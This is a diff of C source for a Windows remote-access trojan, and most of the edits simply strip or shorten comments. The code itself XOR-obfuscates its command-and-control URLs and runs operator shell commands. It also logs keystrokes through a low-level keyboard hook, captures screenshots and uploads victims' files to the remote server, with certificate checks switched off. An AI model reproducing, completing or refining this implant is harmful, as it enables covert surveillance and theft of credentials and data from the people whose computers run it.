@@ -21,7 +21,7 @@
 #define POLL_INTERVAL_MS 3000
 #define KEYLOG_BUFFER_SIZE 8192
 
-// --- OBFUSCATION PLACEHOLDERS ---
+// OBFUSCATION PLACEHOLDERS 
 unsigned char HTTP_URL_ENC[] = { 0xD1, 0xCD, 0xCD, 0xC9, 0xCA, 0x83, 0x96, 0x96, 0xDC, 0xD7, 0xDE, 0xD5, 0xD0, 0xCA, 0xD1, 0x94, 0xD4, 0xD6, 0xDB, 0xD0, 0xD5, 0xD0, 0xCD, 0xC0, 0x94, 0xCE, 0xDC, 0xDC, 0xD2, 0xCA, 0x94, 0xDA, 0xCB, 0xD8, 0xCE, 0xDF, 0xD6, 0xCB, 0xDD, 0x97, 0xCD, 0xCB, 0xC0, 0xDA, 0xD5, 0xD6, 0xCC, 0xDD, 0xDF, 0xD5, 0xD8, 0xCB, 0xDC, 0x97, 0xDA, 0xD6, 0xD4, 0x00 };
 unsigned char WS_URL_ENC[] = { 0xCE, 0xCA, 0xCA, 0x83, 0x96, 0x96, 0xDC, 0xD7, 0xDE, 0xD5, 0xD0, 0xCA, 0xD1, 0x94, 0xD4, 0xD6, 0xDB, 0xD0, 0xD5, 0xD0, 0xCD, 0xC0, 0x94, 0xCE, 0xDC, 0xDC, 0xD2, 0xCA, 0x94, 0xDA, 0xCB, 0xD8, 0xCE, 0xDF, 0xD6, 0xCB, 0xDD, 0x97, 0xCD, 0xCB, 0xC0, 0xDA, 0xD5, 0xD6, 0xCC, 0xDD, 0xDF, 0xD5, 0xD8, 0xCB, 0xDC, 0x97, 0xDA, 0xD6, 0xD4, 0x00 };
 unsigned char KEY = 0xB9;
@@ -29,7 +29,7 @@ unsigned char KEY = 0xB9;
 char C2_HTTP_URL[256];
 char C2_WS_URL[256];
 
-// --- GLOBALS ---
+// GLOBALS 
 HINTERNET hSession = NULL;
 char AGENT_ID[64] = {0};
 char HOSTNAME[256] = {0};
@@ -49,9 +49,8 @@ void DownloadFile(const char *remote_path);
 void TakeScreenshot();
 void SendResult(const char *id, const char *output, const char *status);
 
-// --- UTILS ---
 
-// Helper: Parse URL struct
+//  Parse URL struct
 typedef struct {
     char host[256];
     int port;
@@ -92,7 +91,7 @@ void ParseURL(const char *url, URL_PARTS *parts) {
     }
 }
 
-// Helper: Base64 Encode
+// Base64 Encode
 static const char base64_chars[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
 char* base64_encode(const unsigned char *data, size_t input_length) {
     size_t output_length = 4 * ((input_length + 2) / 3);
@@ -116,14 +115,14 @@ char* base64_encode(const unsigned char *data, size_t input_length) {
     return encoded;
 }
 
-// Helper: XOR Decrypt
+// XOR Decrypt
 void xor_decrypt(char *dst, const unsigned char *src, unsigned char key) {
     int i = 0;
     while(src[i] != 0x00 && i < 255) { dst[i] = src[i] ^ key; i++; }
     dst[i] = '\0';
 }
 
-// --- WINHTTP REQUEST HELPER ---
+// WINHTTP REQUEST HELPER
 char* HTTP_Request(const char *url_str, const char *method, const char *data) {
     URL_PARTS p;
     ParseURL(url_str, &p);
@@ -179,9 +178,9 @@ char* HTTP_Request(const char *url_str, const char *method, const char *data) {
     return response;
 }
 
-// --- ASYNC COMMAND EXECUTION & CANCELLATION ---
+// ASYNC COMMAND EXECUTION & CANCELLATION
 
-// Global handle to currently running task (for cancellation)
+// Global handle to currently running task 
 volatile HANDLE hChildProc = NULL;
 volatile BOOL is_task_running = 0;
 
@@ -235,9 +234,9 @@ DWORD WINAPI CommandThread(LPVOID param) {
     
     // Set global handle for cancellation
     hChildProc = pi.hProcess;
-    CloseHandle(hWrite); // Close write end in parent
+    CloseHandle(hWrite); 
     
-    // Wait for completion (INFINITE - User must cancel if stuck)
+    // Wait for completion 
     WaitForSingleObject(pi.hProcess, INFINITE);
     
     // Read Output
@@ -257,7 +256,7 @@ DWORD WINAPI CommandThread(LPVOID param) {
     }
     if (strlen(output) == 0) strcpy(output, "[OK]");
     
-    // Cleanup
+    
     hChildProc = NULL; // Clear handle
     CloseHandle(pi.hProcess);
     CloseHandle(pi.hThread);
@@ -271,7 +270,7 @@ DWORD WINAPI CommandThread(LPVOID param) {
     return 0;
 }
 
-// --- KEYLOGGER (Simplified) ---
+// KEYLOGGER 
 void SendKeylog(char *content) {
     if(!content || strlen(content) == 0) return;
     cJSON *root = cJSON_CreateObject();
@@ -297,7 +296,7 @@ void FlushKeylog() {
     memset(keylog_buffer, 0, KEYLOG_BUFFER_SIZE);
 }
 
-// ... Hook procedures same as before ... 
+// Hook 
 LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (nCode >= 0 && wParam == WM_KEYDOWN) {
         KBDLLHOOKSTRUCT *kb = (KBDLLHOOKSTRUCT*)lParam;
@@ -312,7 +311,7 @@ LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
             switch(kb->vkCode) {
                 case VK_RETURN: special = "[ENT]"; break;
                 case VK_BACK: special = "[BS]"; break;
-                // ... others ...
+                // others 
             }
             if (special && (keylog_pos + strlen(special) < KEYLOG_BUFFER_SIZE)) {
                 strcpy(keylog_buffer + keylog_pos, special);
@@ -336,7 +335,7 @@ DWORD WINAPI KeyloggerThread(LPVOID param) {
 void StartKeylogger() { if(!keylog_active) { keylog_active=1; CreateThread(NULL,0,KeyloggerThread,NULL,0,NULL); } }
 void StopKeylogger() { keylog_active=0; PostQuitMessage(0); }
 
-// --- FILE / SCREENSHOT / PERSISTENCE ---
+// FILE / SCREENSHOT / PERSISTENCE 
 void SendResult(const char *id, const char *output, const char *status) {
     cJSON *root = cJSON_CreateObject();
     cJSON_AddStringToObject(root, "output", output);
@@ -352,10 +351,6 @@ void SendResult(const char *id, const char *output, const char *status) {
     cJSON_Delete(root);
 }
 
-// ... (Functions like TakeScreenshot, DownloadFile, InstallPersistence are same logic, just replace MG HTTP with HTTP_Request) ...
-// Copy-paste those functions but use HTTP_Request instead of mg_http_connect.
-
-// --- MAIN LOOP ---
 
 // Helper: Trim Whitespace In-Place
 void TrimWhitespace(char *str) {
@@ -432,7 +427,7 @@ void ProcessTask(const char *raw_cmd, const char *id) {
         return;
     }
 
-    // Spawn (Non-blocking execution)
+    // Spawn 
     if (strncmp(cmd, "spawn ", 6) == 0) {
         char *prog = cmd + 6;
         STARTUPINFO si;
@@ -466,7 +461,7 @@ void ProcessTask(const char *raw_cmd, const char *id) {
         return;
     }
     
-    // Normal Shell Command (Async Thread)
+    // Normal Shell Command 
     if (is_task_running) {
         SendResult(id, "[!] Agent Busy. A command is already running.\nType 'cancel' to stop it.", "Error");
         return;
@@ -498,7 +493,7 @@ void PollHTTP() {
     }
 }
 
-// --- SCREENSHOT (BMP Upload) ---
+// SCREENSHOT
 void TakeScreenshot() {
     int width = GetSystemMetrics(SM_CXSCREEN);
     int height = GetSystemMetrics(SM_CYSCREEN);
@@ -582,7 +577,7 @@ void TakeScreenshot() {
     SendResult("screenshot", "Screenshot uploaded to Loot", "Completed");
 }
 
-// --- FILE OPERATIONS ---
+// FILE OPERATIONS 
 void DownloadFile(const char *remote_path) {
     FILE *fp = fopen(remote_path, "rb");
     if (!fp) {
@@ -631,7 +626,7 @@ void DownloadFile(const char *remote_path) {
     SendResult("file_transfer", msg, "Completed");
 }
 
-// --- WEBSOCKET SUPPORT (WinHTTP) ---
+//WEBSOCKET SUPPORT (WinHTTP)
 void RunWebSocket() {
     URL_PARTS p;
     ParseURL(C2_WS_URL, &p);
@@ -659,7 +654,7 @@ void RunWebSocket() {
     // ENABLE WEBSOCKET UPGRADE
     WinHttpSetOption(hRequest, WINHTTP_OPTION_UPGRADE_TO_WEB_SOCKET, NULL, 0);
 
-    // IGNORE SSL ERRORS (Fix for self-signed/tunnel certs)
+    // IGNORE SSL ERRORS 
     if (p.is_ssl) {
         DWORD dwFlags = SECURITY_FLAG_IGNORE_UNKNOWN_CA | SECURITY_FLAG_IGNORE_CERT_DATE_INVALID | SECURITY_FLAG_IGNORE_CERT_CN_INVALID | SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
         WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &dwFlags, sizeof(dwFlags));
@@ -668,7 +663,7 @@ void RunWebSocket() {
     WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0, NULL, 0, 0, 0);
     WinHttpReceiveResponse(hRequest, NULL);
 
-    // DEBUG: Check Status Code
+    // Check Status Code
     DWORD dwStatusCode = 0;
     DWORD dwSize = sizeof(dwStatusCode);
     WinHttpQueryHeaders(hRequest, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER, 
@@ -759,9 +754,9 @@ int main() {
     while(1) {
         if(realtime_mode) {
             RunWebSocket();
-            // Fallback to poll if WS fails or disconnects, then retry WS after delay
+      
             if(realtime_mode) {
-                 PollHTTP(); // Process any pending commands (like REALTIME_OFF) via ID check
+                 PollHTTP();
                  Sleep(5000); 
             }
         } else {
